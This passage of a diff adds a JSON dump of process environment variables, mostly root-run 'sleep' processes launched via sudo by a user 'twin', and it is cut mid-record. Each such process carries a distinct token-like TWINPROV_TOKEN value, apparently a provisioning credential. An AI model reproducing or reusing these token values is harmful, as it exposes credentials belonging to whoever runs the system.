+      "args": "MEMORY_PRESSURE_WATCH /sys/fs/cgroup/system.slice/twin-beacon-loop.service/memory.pressure"
+    },
+    {
+      "pid": 13461,
+      "comm": "beacon",
+      "args": "MEMORY_PRESSURE_WRITE c29tZSAyMDAwMDAgMjAwMDAwMAA="
+    },
+    {
+      "pid": 13483,
+      "comm": "sleep",
+      "args": "TWINPROV_TOKEN TWINPROV_efd2ddf023015e7bf1f8e43f6eb5b74c"
+    },
+    {
+      "pid": 13483,
+      "comm": "sleep",
+      "args": "SHELL /bin/bash"
+    },
+    {
+      "pid": 13483,
+      "comm": "sleep",
+      "args": "SUDO_GID 1000"
+    },
+    {
+      "pid": 13483,
+      "comm": "sleep",
+      "args": "SUDO_COMMAND /usr/bin/bash -s"
+    },
+    {
+      "pid": 13483,
+      "comm": "sleep",
+      "args": "SUDO_USER twin"
+    },
+    {
+      "pid": 13483,
+      "comm": "sleep",
+      "args": "PWD /home/twin"
+    },
+    {
+      "pid": 13483,
+      "comm": "sleep",
+      "args": "LOGNAME root"
+    },
+    {
+      "pid": 13483,
+      "comm": "sleep",
+      "args": "_ /usr/bin/nohup"
+    },
+    {
+      "pid": 13483,
+      "comm": "sleep",
+      "args": "SUDO_HOME /home/twin"
+    },
+    {
+      "pid": 13483,
+      "comm": "sleep",
+      "args": "HOME /root"
+    },
+    {
+      "pid": 13483,
+      "comm": "sleep",
+      "args": "LANG C.UTF-8"
+    },
+    {
+      "pid": 13483,
+      "comm": "sleep",
+      "args": "TERM unknown"
+    },
+    {
+      "pid": 13483,
+      "comm": "sleep",
+      "args": "USER root"
+    },
+    {
+      "pid": 13483,
+      "comm": "sleep",
+      "args": "SHLVL 0"
+    },
+    {
+      "pid": 13483,
+      "comm": "sleep",
+      "args": "PATH /usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+    },
+    {
+      "pid": 13483,
+      "comm": "sleep",
+      "args": "SUDO_UID 1000"
+    },
+    {
+      "pid": 13483,
+      "comm": "sleep",
+      "args": "MAIL /var/mail/root"
+    },
+    {
+      "pid": 13622,
+      "comm": "sleep",
+      "args": "TWINPROV_TOKEN TWINPROV_5bd2bfbeb9269cbc457c9226e4d24820"
+    },
+    {
+      "pid": 13622,
+      "comm": "sleep",
+      "args": "SHELL /bin/bash"
+    },
+    {
+      "pid": 13622,
+      "comm": "sleep",
+      "args": "SUDO_GID 1000"
+    },
+    {
+      "pid": 13622,
+      "comm": "sleep",
+      "args": "SUDO_COMMAND /usr/bin/bash -s"
+    },
+    {
+      "pid": 13622,
+      "comm": "sleep",
+      "args": "SUDO_USER twin"
+    },
+    {
+      "pid": 13622,
+      "comm": "sleep",
+      "args": "PWD /home/twin"
+    },
+    {
+      "pid": 13622,
+      "comm": "sleep",
+      "args": "LOGNAME root"
+    },
+    {
+      "pid": 13622,
+      "comm": "sleep",
+      "args": "_ /usr/bin/nohup"
+    },
+    {
+      "pid": 13622,
+      "comm": "sleep",
+      "args": "SUDO_HOME /home/twin"
+    },
+    {
+      "pid": 13622,
+      "comm": "sleep",
+      "args": "HOME /root"
+    },
+    {
+      "pid": 13622,
+      "comm": "sleep",
+      "args": "LANG C.UTF-8"
+    },
+    {
+      "pid": 13622,
+      "comm": "sleep",
+      "args": "TERM unknown"
+    },
+    {
+      "pid": 13622,
+      "comm": "sleep",
+      "args": "USER root"
+    },
+    {
+      "pid": 13622,
+      "comm": "sleep",
+      "args": "SHLVL 0"
+    },
+    {
+      "pid": 13622,
+      "comm": "sleep",
+      "args": "PATH /usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+    },
+    {
+      "pid": 13622,
+      "comm": "sleep",
+      "args": "SUDO_UID 1000"
+    },
+    {
+      "pid": 13622,
+      "comm": "sleep",
+      "args": "MAIL /var/mail/root"
+    },
+    {
+      "pid": 13708,
+      "comm": "sleep",
+      "args": "TWINPROV_TOKEN TWINPROV_5c71069abcadd1767ee9394e7f17fd53"
+    },
+    {
+      "pid": 13708,
+      "comm": "sleep",
+      "args": "SHELL /bin/bash"
+    },
+    {
+      "pid": 13708,
+      "comm": "sleep",
+      "args": "SUDO_GID 1000"
+    },
+    {
+      "pid": 13708,
+      "comm": "sleep",
+      "args": "SUDO_COMMAND /usr/bin/bash -s"
+    },
+    {
+      "pid": 13708,
+      "comm": "sleep",
+      "args": "SUDO_USER twin"
+    },
+    {
+      "pid": 13708,
+      "comm": "sleep",
+      "args": "PWD /home/twin"
+    },
+    {
+      "pid": 13708,
+      "comm": "sleep",
+      "args": "LOGNAME root"
+    },
+    {
+      "pid": 13708,
+      "comm": "sleep",
+      "args": "_ /usr/bin/nohup"
+    },
+    {
+      "pid": 13708,
+      "comm": "sleep",
+      "args": "SUDO_HOME /home/twin"
+    },
+    {
+      "pid": 13708,
+      "comm": "sleep",
+      "args": "HOME /root"
+    },
+    {
+      "pid": 13708,
+      "comm": "sleep",
+      "args": "LANG C.UTF-8"
+    },
+    {
+      "pid": 13708,
+      "comm": "sleep",
+      "args": "TERM unknown"
+    },
+    {
+      "pid": 13708,
+      "comm": "sleep",
+      "args": "USER root"
+    },
+    {
+      "pid": 13708,
+      "comm": "sleep",
+      "args": "SHLVL 0"
+    },
+    {
+      "pid": 13708,
+      "comm": "sleep",
+      "args": "PATH /usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+    },
+    {
+      "pid": 13708,
+      "comm": "sleep",
+      "args": "SUDO_UID 1000"
+    },
+    {
+      "pid": 13708,
+      "comm": "sleep",
+      "args": "MAIL /var/mail/root"
+    },
+    {
+      "pid": 14646,
+      "comm": "sleep",
+      "args": "TWINPROV_TOKEN TWINPROV_19a9bf0aa61430029a7bc89ef57aa51c"
+    },
+    {
+      "pid": 14646,
+      "comm": "sleep",
+      "args": "SHELL /bin/bash"
+    },
+    {
+      "pid": 14646,
+      "comm": "sleep",
+      "args": "SUDO_GID 1000"
+    },
+    {
+      "pid": 14646,
+      "comm": "sleep",
+      "args": "SUDO_COMMAND /usr/bin/bash -s"
+    },
+    {
+      "pid": 14646,
+      "comm": "sleep",
+      "args": "SUDO_USER twin"
+    },
+    {
+      "pid": 14646,
+      "comm": "sleep",
+      "args": "PWD /home/twin"
+    },
+    {
+      "pid": 14646,
+      "comm": "sleep",
+      "args": "LOGNAME root"
+    },
+    {
+      "pid": 14646,
+      "comm": "sleep",
+      "args": "_ /usr/bin/nohup"
+    },
+    {
+      "pid": 14646,
+      "comm": "sleep",
+      "args": "SUDO_HOME /home/twin"
+    },
+    {
+      "pid": 14646,
+      "comm": "sleep",
+      "args": "HOME /root"
+    },
+    {
+      "pid": 14646,
+      "comm": "sleep",
+      "args": "LANG C.UTF-8"
+    },
+    {
+      "pid": 14646,
+      "comm": "sleep",
+      "args": "TERM unknown"
+    },
+    {
+      "pid": 14646,
+      "comm": "sleep",
+      "args": "USER root"
+    },
+    {
+      "pid": 14646,
+      "comm": "sleep",
+      "args": "SHLVL 0"
+    },
+    {
+      "pid": 14646,
+      "comm": "sleep",
+      "args": "PATH /usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+    },
+    {
+      "pid": 14646,
+      "comm": "sleep",
+      "args": "SUDO_UID 1000"
+    },
+    {
+      "pid": 14646,
+      "comm": "sleep",
+      "args": "MAIL /var/mail/root"
+    },
+    {
+      "pid": 15080,
+      "comm": "sleep",
+      "args": "TWINPROV_TOKEN TWINPROV_632322e90489eb344befdd12968412c5"
+    },
+    {
+      "pid": 15080,
+      "comm": "sleep",
+      "args": "SHELL /bin/bash"
+    },
+    {
+      "pid": 15080,
+      "comm": "sleep",
+      "args": "SUDO_GID 1000"
+    },
+    {
+      "pid": 15080,
+      "comm": "sleep",
+      "args": "SUDO_COMMAND /usr/bin/bash -s"
+    },
+    {
+      "pid": 15080,
+      "comm": "sleep",
+      "args": "SUDO_USER twin"
+    },
+    {
+      "pid": 15080,
+      "comm": "sleep",
+      "args": "PWD /home/twin"
+    },
+    {
+      "pid": 15080,
+      "comm": "sleep",
+      "args": "LOGNAME root"
+    },
+    {
+      "pid": 15080,
+      "comm": "sleep",
+      "args": "_ /usr/bin/nohup"
+    },
+    {
+      "pid": 15080,
+      "comm": "sleep",
+      "args": "SUDO_HOME /home/twin"
+    },
+    {
+      "pid": 15080,
+      "comm": "sleep",
+      "args": "HOME /root"
+    },
+    {
+      "pid": 15080,
+      "comm": "sleep",
+      "args": "LANG C.UTF-8"
+    },
+    {
+      "pid": 15080,
+      "comm": "sleep",
+      "args": "TERM unknown"
+    },
+    {
+      "pid": 15080,
+      "comm": "sleep",
+      "args": "USER root"
+    },
+    {
+      "pid": 15080,
+      "comm": "sleep",
+      "args": "SHLVL 0"
+    },
+    {
+      "pid": 15080,
+      "comm": "sleep",
+      "args": "PATH /usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+    },
+    {
+      "pid": 15080,
+      "comm": "sleep",
+      "args": "SUDO_UID 1000"
+    },
+    {
+      "pid": 15080,
+      "comm": "sleep",
+      "args": "MAIL /var/mail/root"
+    },
+    {
+      "pid": 15484,
+      "comm": "sleep",
+      "args": "TWINPROV_TOKEN TWINPROV_24b11af981f94100f66b07ec33527c63"
+    },
+    {
+      "pid": 15484,
+      "comm": "sleep",
+      "args": "SHELL /bin/bash"
+    },
+    {
+      "pid": 15484,
+      "comm": "sleep",
+      "args": "SUDO_GID 1000"
+    },
+    {
+      "pid": 15484,
+      "comm": "sleep",
+      "args": "SUDO_COMMAND /usr/bin/bash -s"
+    },
+    {
+      "pid": 15484,
+      "comm": "sleep",
+      "args": "SUDO_USER twin"
+    },
+    {
+      "pid": 15484,
+      "comm": "sleep",
+      "args": "PWD /home/twin"
+    },
+    {
+      "pid": 15484,
+      "comm": "sleep",
+      "args": "LOGNAME root"
+    },
+    {
+      "pid": 15484,
+      "comm": "sleep",
+      "args": "_ /usr/bin/nohup"
+    },
+    {
+      "pid": 15484,
+      "comm": "sleep",
+      "args": "SUDO_HOME /home/twin"
+    },
+    {
+      "pid": 15484,
+      "comm": "sleep",
+      "args": "HOME /root"
+    },
+    {
+      "pid": 15484,
+      "comm": "sleep",
+      "args": "LANG C.UTF-8"
+    },
+    {
+      "pid": 15484,
+      "comm": "sleep",
+      "args": "TERM unknown"
+    },
+    {
+      "pid": 15484,
+      "comm": "sleep",
+      "args": "USER root"
+    },
+    {
+      "pid": 15484,
+      "comm": "sleep",
+      "args": "SHLVL 0"
+    },
+    {
+      "pid": 15484,
+      "comm": "sleep",
+      "args": "PATH /usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+    },
+    {
+      "pid": 15484,
+      "comm": "sleep",
+      "args": "SUDO_UID 1000"
+    },
+    {
+      "pid": 15484,
+      "comm": "sleep",
+      "args": "MAIL /var/mail/root"
+    },
+    {
+      "pid": 16051,
+      "comm": "sleep",
+      "args": "TWINPROV_TOKEN TWINPROV_1e8ae0c908e2af474b1949c4f0e3b02e"
+    },
+    {
+      "pid": 16051,
+      "comm": "sleep",
+      "args": "SHELL /bin/bash"
+    },
+    {
+      "pid": 16051,
+      "comm": "sleep",
+      "args": "SUDO_GID 1000"
+    },
+    {
+      "pid": 16051,
+      "comm": "sleep",
+      "args": "SUDO_COMMAND /usr/bin/bash -s"
+    },
+    {
+      "pid": 16051,
+      "comm": "sleep",
+      "args": "SUDO_USER twin"
+    },
+    {
+      "pid": 16051,
+      "comm": "sleep",
+      "args": "PWD /home/twin"
+    },
+    {
+      "pid": 16051,
+      "comm": "sleep",
+      "args": "LOGNAME root"
+    },
+    {
+      "pid": 16051,
+      "comm": "sleep",
+      "args": "_ /usr/bin/nohup"
+    },
+    {
+      "pid": 16051,
+      "comm": "sleep",
+      "args": "SUDO_HOME /home/twin"
+    },
+    {
+      "pid": 16051,
+      "comm": "sleep",
+      "args": "HOME /root"
+    },
+    {
+      "pid": 16051,
+      "comm": "sleep",
+      "args": "LANG C.UTF-8"
+    },
+    {
+      "pid": 16051,
+      "comm": "sleep",
+      "args": "TERM unknown"
+    },
+    {
+      "pid": 16051,
+      "comm": "sleep",
+      "args": "USER root"
+    },
+    {
+      "pid": 16051,
+      "comm": "sleep",
+      "args": "SHLVL 0"
+    },
+    {
+      "pid": 16051,
+      "comm": "sleep",
+      "args": "PATH /usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+    },
+    {
+      "pid": 16051,
+      "comm": "sleep",
+      "args": "SUDO_UID 1000"
+    },
+    {
+      "pid": 16051,
+      "comm": "sleep",
+      "args": "MAIL /var/mail/root"
+    },
+    {
+      "pid": 16434,
+      "comm": "sleep",
+      "args": "TWINPROV_TOKEN TWINPROV_845960ed100194c4c48b7175d4e56e7d"
+    },
+    {
+      "pid": 16434,
+      "comm": "sleep",
+      "args": "SHELL /bin/bash"
+    },
+    {
+      "pid": 16434,
+      "comm": "sleep",
+      "args": "SUDO_GID 1000"
+    },
+    {
+      "pid": 16434,
+      "comm": "sleep",
+      "args": "SUDO_COMMAND /usr/bin/bash -s"
+    },
+    {
+      "pid": 16434,
+      "comm": "sleep",
+      "args": "SUDO_USER twin"
+    },
+    {
+      "pid": 16434,
+      "comm": "sleep",
+      "args": "PWD /home/twin"
+    },
+    {
+      "pid": 16434,
+      "comm": "sleep",
+      "args": "LOGNAME root"
+    },
+    {
+      "pid": 16434,
+      "comm": "sleep",
+      "args": "_ /usr/bin/nohup"
+    },
+    {
+      "pid": 16434,
+      "comm": "sleep",
+      "args": "SUDO_HOME /home/twin"
+    },
+    {
+      "pid": 16434,
+      "comm": "sleep",
+      "args": "HOME /root"
+    },
+    {
+      "pid": 16434,
+      "comm": "sleep",
+      "args": "LANG C.UTF-8"
+    },
+    {
+      "pid": 16434,
+      "comm": "sleep",
+      "args": "TERM unknown"
+    },
+    {
+      "pid": 16434,
+      "comm": "sleep",
+      "args": "USER root"
+    },
+    {
+      "pid": 16434,
+      "comm": "sleep",
+      "args": "SHLVL 0"
+    },
+    {
+      "pid": 16434,
+      "comm": "sleep",
+      "args": "PATH /usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+    },
+    {
+      "pid": 16434,
+      "comm": "sleep",
+      "args": "SUDO_UID 1000"
+    },
+    {
+      "pid": 16434,
+      "comm": "sleep",
+      "args": "MAIL /var/mail/root"
+    },
+    {
+      "pid": 16797,
+      "comm": "agetty",
+      "args": "LANG C.UTF-8"
+    },
+    {
+      "pid": 16797,
+      "comm": "agetty",
+      "args": "PATH /usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin"
+    },
+    {
+      "pid": 16797,
+      "comm": "agetty",
+      "args": "USER root"
+    },
+    {
+      "pid": 16797,
+      "comm": "agetty",
+      "args": "INVOCATION_ID d86f6e6f4bc546dcbd46168aa9203989"
+    },
+    {
+      "pid": 16797,
+      "comm": "agetty",
+      "args": "TERM vt220"
+    },
+    {
+      "pid": 16797,
+      "comm": "agetty",
+      "args": "CREDENTIALS_DIRECTORY /run/credentials/serial-getty@ttyS0.service"
+    },
+    {
+      "pid": 16797,
+      "comm": "agetty",
+      "args": "SYSTEMD_EXEC_PID 16797"
+    },
+    {
+      "pid": 16797,
+      "comm": "agetty",
+      "args": "MEMORY_PRESSURE_WATCH /sys/fs/cgroup/system.slice/system-serial\\x2dgetty.slice/serial-getty@ttyS0.service/memory.pressure"
+    },
+    {
+      "pid": 16797,
+      "comm": "agetty",
+      "args": "MEMORY_PRESSURE_WRITE c29tZSAyMDAwMDAgMjAwMDAwMAA="
+    },
+    {
+      "pid": 17218,
+      "comm": "sleep",
+      "args": "TWINPROV_TOKEN TWINPROV_4f8112ea9a01f693d2adc61f7aab1397"
+    },
+    {
+      "pid": 17218,
+      "comm": "sleep",
+      "args": "SHELL /bin/bash"
+    },
+    {
+      "pid": 17218,
+      "comm": "sleep",
+      "args": "SUDO_GID 1000"
+    },
+    {
+      "pid": 17218,
+      "comm": "sleep",
+      "args": "SUDO_COMMAND /usr/bin/bash -s"
+    },
+    {
+      "pid": 17218,
+      "comm": "sleep",
+      "args": "SUDO_USER twin"
+    },
+    {
+      "pid": 17218,
+      "comm": "sleep",
+      "args": "PWD /home/twin"
+    },
+    {
+      "pid": 17218,
+      "comm": "sleep",
+      "args": "LOGNAME root"
+    },
+    {
+      "pid": 17218,
+      "comm": "sleep",
+      "args": "_ /usr/bin/nohup"
+    },
+    {
+      "pid": 17218,
+      "comm": "sleep",
+      "args": "SUDO_HOME /home/twin"
+    },
+    {
+      "pid": 17218,
+      "comm": "sleep",
+      "args": "HOME /root"
+    },
+    {
+      "pid": 17218,
+      "comm": "sleep",
+      "args": "LANG C.UTF-8"
+    },
+    {
+      "pid": 17218,
+      "comm": "sleep",
+      "args": "TERM unknown"
+    },
+    {
+      "pid": 17218,
+      "comm": "sleep",
+      "args": "USER root"
+    },
+    {
+      "pid": 17218,
+      "comm": "sleep",
+      "args": "SHLVL 0"
+    },
+    {
+      "pid": 17218,
+      "comm": "sleep",
+      "args": "PATH /usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+    },
+    {
+      "pid": 17218,
+      "comm": "sleep",
+      "args": "SUDO_UID 1000"
+    },
+    {
+      "pid": 17218,
+      "comm": "sleep",
+      "args": "MAIL /var/mail/root"
+    },
+    {
+      "pid": 19906,
+      "comm": "sleep",
+      "args": "TWINPROV_TOKEN TWINPROV_acb4b023fb3bb5962a6d719336e61625"
+    },
+    {
+      "pid": 19906,
+      "comm": "sleep",
+      "args": "SHELL /bin/bash"
+    },
+    {
+      "pid": 19906,
+      "comm": "sleep",
+      "args": "SUDO_GID 1000"
+    },
+    {
+      "pid": 19906,
+      "comm": "sleep",
+      "args": "SUDO_COMMAND /usr/bin/bash -s"
+    },
+    {
+      "pid": 19906,
+      "comm": "sleep",
+      "args": "SUDO_USER twin"
+    },
+    {
+      "pid": 19906,
+      "comm": "sleep",
+      "args": "PWD /home/twin"
+    },
+    {
+      "pid": 19906,
+      "comm": "sleep",
+      "args": "LOGNAME root"
+    },
+    {
+      "pid": 19906,
+      "comm": "sleep",
+      "args": "_ /usr/bin/nohup"
+    },
+    {
+      "pid": 19906,
+      "comm": "sleep",
+      "args": "SUDO_HOME /home/twin"
+    },
+    {
+      "pid": 19906,
+      "comm": "sleep",
+      "args": "HOME /root"
+    },
+    {
+      "pid": 19906,
+      "comm": "sleep",
+      "args": "LANG C.UTF-8"
+    },
+    {
+      "pid": 19906,
+      "comm": "sleep",
+      "args": "TERM unknown"
+    },
+    {
+      "pid": 19906,
+      "comm": "sleep",
+      "args": "USER root"
+    },
+    {
+      "pid": 19906,
+      "comm": "sleep",
+      "args": "SHLVL 0"
+    },
+    {
+      "pid": 19906,
+      "comm": "sleep",
+      "args": "PATH /usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+    },
+    {
+      "pid": 19906,
+      "comm": "sleep",
+      "args": "SUDO_UID 1000"
+    },
+    {
+      "pid": 19906,
+      "comm": "sleep",
+      "args": "MAIL /var/mail/root"
+    },
+    {
+      "pid": 20045,
+      "comm": "sleep",
+      "args": "TWINPROV_TOKEN TWINPROV_27e7a40f592795064553383773bf4ea6"
+    },
+    {
+      "pid": 20045,
+      "comm": "sleep",
+      "args": "SHELL /bin/bash"
+    },
+    {
+      "pid": 20045,
+      "comm": "sleep",
+      "args": "SUDO_GID 1000"
+    },
+    {
+      "pid": 20045,
+      "comm": "sleep",
+      "args": "SUDO_COMMAND /usr/bin/bash -s"
+    },
+    {
+      "pid": 20045,
+      "comm": "sleep",
+      "args": "SUDO_USER twin"
+    },
+    {
+      "pid": 20045,
+      "comm": "sleep",
+      "args": "PWD /home/twin"
+    },
+    {
+      "pid": 20045,
+      "comm": "sleep",
+      "args": "LOGNAME root"
+    },
+    {
+      "pid": 20045,
+      "comm": "sleep",
+      "args": "_ /usr/bin/nohup"
+    },
+    {
+      "pid": 20045,
+      "comm": "sleep",
+      "args": "SUDO_HOME /home/twin"
+    },
+    {
+      "pid": 20045,
+      "comm": "sleep",
+      "args": "HOME /root"
+    },
+    {
+      "pid": 20045,
+      "comm": "sleep",
+      "args": "LANG C.UTF-8"
+    },
+    {
+      "pid": 20045,
+      "comm": "sleep",
+      "args": "TERM unknown"
+    },
+    {
+      "pid": 20045,
+      "comm": "sleep",
+      "args": "USER root"
+    },
+    {
+      "pid": 20045,
+      "comm": "sleep",
+      "args": "SHLVL 0"
+    },
+    {
+      "pid": 20045,
+      "comm": "sleep",
+      "args": "PATH /usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+    },
+    {
+      "pid": 20045,
+      "comm": "sleep",
+      "args": "SUDO_UID 1000"
+    },
+    {
+      "pid": 20045,
+      "comm": "sleep",
+      "args": "MAIL /var/mail/root"
+    },
+    {
+      "pid": 20432,
+      "comm": "sleep",
+      "args": "TWINPROV_TOKEN TWINPROV_092bc225d70eb1a8a7ac8bef7ad04050"
+    },
+    {
+      "pid": 20432,
+      "comm": "sleep",
+      "args": "SHELL /bin/bash"
+    },
+    {
+      "pid": 20432,
+      "comm": "sleep",
+      "args": "SUDO_GID 1000"
+    },
+    {
+      "pid": 20432,
+      "comm": "sleep",
+      "args": "SUDO_COMMAND /usr/bin/bash -s"
+    },
+    {
+      "pid": 20432,
+      "comm": "sleep",
+      "args": "SUDO_USER twin"
+    },
+    {
+      "pid": 20432,
+      "comm": "sleep",
+      "args": "PWD /home/twin"
+    },
+    {
+      "pid": 20432,
+      "comm": "sleep",
+      "args": "LOGNAME root"
+    },
+    {
+      "pid": 20432,
+      "comm": "sleep",
+      "args": "_ /usr/bin/nohup"
+    },
+    {
+      "pid": 20432,
+      "comm": "sleep",
+      "args": "SUDO_HOME /home/twin"
+    },
+    {
+      "pid": 20432,
+      "comm": "sleep",
+      "args": "HOME /root"
+    },
+    {
+      "pid": 20432,
+      "comm": "sleep",
+      "args": "LANG C.UTF-8"
+    },
+    {
+      "pid": 20432,
+      "comm": "sleep",
+      "args": "TERM unknown"
+    },
+    {
+      "pid": 20432,
+      "comm": "sleep",
+      "args": "USER root"
+    },
+    {
+      "pid": 20432,
+      "comm": "sleep",
+      "args": "SHLVL 0"
+    },
+    {
+      "pid": 20432,
+      "comm": "sleep",
+      "args": "PATH /usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+    },
+    {
+      "pid": 20432,
+      "comm": "sleep",
+      "args": "SUDO_UID 1000"
+    },
+    {
+      "pid": 20432,
+      "comm": "sleep",
+      "args": "MAIL /var/mail/root"
+    },
+    {
+      "pid": 20815,
+      "comm": "sleep",
+      "args": "TWINPROV_TOKEN TWINPROV_9e098efff899287c240728fab6d3e1d9"
+    },
+    {
+      "pid": 20815,
+      "comm": "sleep",
+      "args": "SHELL /bin/bash"
+    },
+    {
+      "pid": 20815,
+      "comm": "sleep",
+      "args": "SUDO_GID 1000"
+    },
+    {
+      "pid": 20815,
+      "comm": "sleep",
+      "args": "SUDO_COMMAND /usr/bin/bash -s"
+    },
+    {
+      "pid": 20815,
+      "comm": "sleep",
+      "args": "SUDO_USER twin"
+    },
+    {
+      "pid": 20815,
+      "comm": "sleep",
+      "args": "PWD /home/twin"
+    },
+    {
+      "pid": 20815,
+      "comm": "sleep",
+      "args": "LOGNAME root"
+    },
+    {
+      "pid": 20815,
+      "comm": "sleep",
+      "args": "_ /usr/bin/nohup"
+    },
+    {
+      "pid": 20815,
+      "comm": "sleep",
+      "args": "SUDO_HOME /home/twin"
+    },
+    {
+      "pid": 20815,
+      "comm": "sleep",
+      "args": "HOME /root"
+    },
+    {
+      "pid": 20815,
+      "comm": "sleep",
+      "args": "LANG C.UTF-8"
+    },
+    {
+      "pid": 20815,
+      "comm": "sleep",
+      "args": "TERM unknown"
+    },
+    {
+      "pid": 20815,
+      "comm": "sleep",
+      "args": "USER root"
+    },
+    {
+      "pid": 20815,
+      "comm": "sleep",
+      "args": "SHLVL 0"
+    },
+    {
+      "pid": 20815,
+      "comm": "sleep",
+      "args": "PATH /usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+    },
+    {
+      "pid": 20815,
+      "comm": "sleep",
+      "args": "SUDO_UID 1000"
+    },
+    {
+      "pid": 20815,
+      "comm": "sleep",
+      "args": "MAIL /var/mail/root"
+    },
+    {
+      "pid": 21199,
+      "comm": "sleep",
+      "args": "TWINPROV_TOKEN TWINPROV_d4feb1dbe6be23b23413d57bc6556d30"
+    },
+    {
+      "pid": 21199,
+      "comm": "sleep",
+      "args": "SHELL /bin/bash"
+    },
+    {
+      "pid": 21199,
+      "comm": "sleep",
+      "args": "SUDO_GID 1000"
+    },
+    {
+      "pid": 21199,
+      "comm": "sleep",
+      "args": "SUDO_COMMAND /usr/bin/bash -s"
+    },
+    {
+      "pid": 21199,
+      "comm": "sleep",
+      "args": "SUDO_USER twin"
+    },
+    {
+      "pid": 21199,
+      "comm": "sleep",
+      "args": "PWD /home/twin"
+    },
+    {
+      "pid": 21199,
+      "comm": "sleep",
+      "args": "LOGNAME root"
+    },
+    {
+      "pid": 21199,
+      "comm": "sleep",
+      "args": "_ /usr/bin/nohup"
+    },
+    {
+      "pid": 21199,
+      "comm": "sleep",
+      "args": "SUDO_HOME /home/twin"
+    },
+    {
+      "pid": 21199,
+      "comm": "sleep",
+      "args": "HOME /root"
+    },
+    {
+      "pid": 21199,
+      "comm": "sleep",
+      "args": "LANG C.UTF-8"
+    },
+    {
+      "pid": 21199,
+      "comm": "sleep",
+      "args": "TERM unknown"
+    },
+    {
+      "pid": 21199,
+      "comm": "sleep",
+      "args": "USER root"
+    },
+    {
+      "pid": 21199,
+      "comm": "sleep",
+      "args": "SHLVL 0"
+    },
+    {
+      "pid": 21199,
+      "comm": "sleep",
+      "args": "PATH /usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+    },
+    {
+      "pid": 21199,
+      "comm": "sleep",
+      "args": "SUDO_UID 1000"
+    },
+    {
+      "pid": 21199,
+      "comm": "sleep",
+      "args": "MAIL /var/mail/root"
+    },
+    {
+      "pid": 22170,
+      "comm": "sleep",
+      "args": "TWINPROV_TOKEN TWINPROV_e1dd32d3979bfd90e7bf78e2fa599752"
+    },
+    {
+      "pid": 22170,
+      "comm": "sleep",
+      "args": "SHELL /bin/bash"
+    },
+    {
+      "pid": 22170,
+      "comm": "sleep",
+      "args": "SUDO_GID 1000"
+    },
+    {
+      "pid": 22170,
+      "comm": "sleep",
+      "args": "SUDO_COMMAND /usr/bin/bash -s"
+    },
+    {
+      "pid": 22170,
+      "comm": "sleep",
+      "args": "SUDO_USER twin"
+    },
+    {
+      "pid": 22170,
+      "comm": "sleep",
+      "args": "PWD /home/twin"
+    },
+    {
+      "pid": 22170,
+      "comm": "sleep",
+      "args": "LOGNAME root"
+    },
+    {
+      "pid": 22170,
+      "comm": "sleep",
+      "args": "_ /usr/bin/nohup"
+    },
+    {
+      "pid": 22170,
+      "comm": "sleep",
+      "args": "SUDO_HOME /home/twin"
+    },
+    {
+      "pid": 22170,
+      "comm": "sleep",
+      "args": "HOME /root"
+    },
+    {
+      "pid": 22170,
+      "comm": "sleep",
+      "args": "LANG C.UTF-8"
+    },
+    {
+      "pid": 22170,
+      "comm": "sleep",
+      "args": "TERM unknown"
+    },
+    {
+      "pid": 22170,
+      "comm": "sleep",
+      "args": "USER root"
+    },
+    {
+      "pid": 22170,
+      "comm": "sleep",
+      "args": "SHLVL 0"
+    },
+    {
+      "pid": 22170,
+      "comm": "sleep",
+      "args": "PATH /usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+    },
+    {
+      "pid": 22170,
+      "comm": "sleep",
+      "args": "SUDO_UID 1000"
+    },
+    {
+      "pid": 22170,
+      "comm": "sleep",
+      "args": "MAIL /var/mail/root"
+    },
+    {
+      "pid": 22270,
+      "comm": "sh",
+      "args": "SUDO_GID 1000"
+    },
+    {
+      "pid": 22270,
+      "comm": "sh",
+      "args": "MAIL /var/mail/root"
+    },
+    {
+      "pid": 22270,
+      "comm": "sh",
+      "args": "USER root"
+    },
+    {
+      "pid": 22270,
+      "comm": "sh",
+      "args": "HOME /root"
+    },
+    {
+      "pid": 22270,
+      "comm": "sh",
+      "args": "SUDO_HOME /home/twin"
+    },
+    {
+      "pid": 22270,
+      "comm": "sh",
+      "args": "SUDO_UID 1000"
+    },
+    {
+      "pid": 22270,
+      "comm": "sh",
+      "args": "LOGNAME root"
+    },
+    {
+      "pid": 22270,
+      "comm": "sh",
+      "args": "TERM unknown"
+    },
+    {
+      "pid": 22270,
+      "comm": "sh",
+      "args": "PATH /usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+    },
+    {
+      "pid": 22270,
+      "comm": "sh",
+      "args": "LANG C.UTF-8"
+    },
+    {
+      "pid": 22270,
+      "comm": "sh",
+      "args": "SUDO_COMMAND /usr/bin/sh -s"
+    },
+    {
+      "pid": 22270,
+      "comm": "sh",
+      "args": "SHELL /bin/bash"
+    },
+    {
+      "pid": 22270,
+      "comm": "sh",
+      "args": "SUDO_USER twin"
+    },
+    {
+      "pid": 22270,
+      "comm": "sh",
+      "args": "PWD /home/twin"
+    },
+    {
+      "pid": 22271,
+      "comm": "sh",
+      "args": "SUDO_GID 1000"
+    },
+    {
+      "pid": 22271,
+      "comm": "sh",
+      "args": "MAIL /var/mail/root"
+    },
+    {
+      "pid": 22271,
+      "comm": "sh",
+      "args": "USER root"
+    },
+    {
+      "pid": 22271,
+      "comm": "sh",
+      "args": "HOME /root"
+    },
+    {
+      "pid": 22271,
